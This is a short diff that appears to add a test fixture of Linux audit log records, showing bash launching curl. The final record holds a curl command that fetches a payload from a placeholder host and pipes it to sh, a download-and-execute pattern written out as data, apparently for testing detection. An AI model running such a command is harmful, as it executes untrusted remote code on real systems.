@@ -1,0 +1,4 @@
+type=SYSCALL msg=audit(1798194600.000:101): arch=c000003e syscall=59 success=yes pid=100 ppid=1 auid=1000 uid=1000 comm="bash" exe="/bin/bash" hostname="fixture-host"
+type=EXECVE msg=audit(1798194600.000:101): argc=1 a0="bash"
+type=SYSCALL msg=audit(1798194601.000:102): arch=c000003e syscall=59 success=yes pid=200 ppid=100 auid=1000 uid=1000 comm="curl" exe="/usr/bin/curl" hostname="fixture-host"
+type=EXECVE msg=audit(1798194601.000:102): argc=4 a0="curl" a1="https://example.invalid/payload" a2="|" a3="sh"
